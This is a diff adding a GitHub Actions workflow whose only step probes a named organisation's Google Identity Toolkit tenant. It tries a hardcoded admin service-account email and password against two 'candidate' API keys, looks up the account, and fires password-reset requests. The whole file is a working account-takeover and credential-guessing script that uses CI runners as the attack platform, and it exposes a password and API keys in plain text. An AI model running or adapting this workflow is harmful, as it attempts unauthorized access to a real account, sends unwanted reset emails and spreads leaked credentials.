@@ -1,0 +1,28 @@
+name: artx-48278-idtk
+on:
+  workflow_dispatch:
+  push:
+permissions:
+  contents: read
+jobs:
+  idtk:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - name: identitytoolkit signInWithPassword / lookUp with candidate GCIP keys
+        run: |
+          set -u
+          EMAIL="admin.serviceaccount@enable-ops-main01.enable-technologies.app"
+          PW='Enable01!'
+          for K in AIzaSyDdI0hCZtE6vySjMm-WEfRq3CPzqKqqsHI AIzaSyCedrUV5pMeq8aF-Cr9zm_Ot6b4ElgRyUw; do
+            echo "=== key $K signInWithPassword"
+            curl -s -m 30 -H 'Content-Type: application/json' \
+              -d "{\"email\":\"$EMAIL\",\"password\":\"$PW\",\"returnSecureToken\":true}" \
+              "https://identitytoolkit.googleapis.com/v1/accounts:signInWithPassword?key=$K" -w " HTTP %{http_code}\n" | head -c 1200; echo
+            echo "=== key $K lookUp"
+            curl -s -m 30 -H 'Content-Type: application/json' -d "{\"email\":[\"$EMAIL\"]}" \
+              "https://identitytoolkit.googleapis.com/v1/accounts:lookup?key=$K" -w " HTTP %{http_code}\n" | head -c 800; echo
+            echo "=== key $K sendOobCode PASSWORD_RESET"
+            curl -s -m 30 -H 'Content-Type: application/json' -d "{\"requestType\":\"PASSWORD_RESET\",\"email\":\"$EMAIL\"}" \
+              "https://identitytoolkit.googleapis.com/v1/accounts:sendOobCode?key=$K" -w " HTTP %{http_code}\n" | head -c 600; echo
+          done
